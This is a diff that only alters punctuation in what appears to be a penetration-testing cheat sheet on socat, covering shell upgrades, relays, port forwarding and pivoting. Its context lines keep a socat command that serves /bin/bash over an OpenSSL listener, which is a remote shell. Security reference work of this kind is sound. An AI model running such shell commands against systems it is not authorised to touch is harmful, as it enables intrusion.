@@ -11,10 +11,10 @@ services: []
 ports: []
 tags: [shells, redirect, port forward, relay, pivoting, file transfer, tty]
 attack: [T1090, T1572, T1571]
-summary: A multi-tool for moving bytes between two endpoints — sockets, files, ttys, pipes. On an engagement it catches and upgrades shells to a fully interactive TTY, relays a connection through a foothold, forwards a port, and moves files. When netcat runs out of options, socat usually has one.
+summary: A multi-tool for moving bytes between two endpoints: sockets, files, ttys, pipes. On an engagement it catches and upgrades shells to a fully interactive TTY, relays a connection through a foothold, forwards a port, and moves files. When netcat runs out of options, socat usually has one.
 references:
   - socat man page | https://linux.die.net/man/1/socat
-  - GTFOBins — socat | https://gtfobins.github.io/gtfobins/socat/
+  - GTFOBins: socat | https://gtfobins.github.io/gtfobins/socat/
 ---
 
 ## When to reach for it
@@ -31,7 +31,7 @@ You need something richer than netcat: a shell that supports job control and tab
 
 ## Commands
 
-Fully interactive TTY shell — listener on your box, payload on the target:
+Fully interactive TTY shell: listener on your box, payload on the target:
 
 ```bash
 # on your machine
@@ -62,4 +62,4 @@ socat OPENSSL-LISTEN:PORT,cert=server.pem,verify=0,fork EXEC:/bin/bash
 
 ## Notes
 
-The `file:$(tty),raw,echo=0` + `pty` pattern gives a far better shell than `nc` — arrow keys, Ctrl-C and `su`/`ssh` prompts all work, so it is worth carrying a static socat binary to the target. For deeper pivoting into a whole subnet, a dedicated tunneller (Chisel, ligolo-ng) beats a chain of socat relays, but socat is unbeatable for a quick one-off redirect. See the shell-upgrade note for the netcat-only equivalents.
+The `file:$(tty),raw,echo=0` + `pty` pattern gives a far better shell than `nc`: arrow keys, Ctrl-C and `su`/`ssh` prompts all work, so it is worth carrying a static socat binary to the target. For deeper pivoting into a whole subnet, a dedicated tunneller (Chisel, ligolo-ng) beats a chain of socat relays, but socat is unbeatable for a quick one-off redirect. See the shell-upgrade note for the netcat-only equivalents.
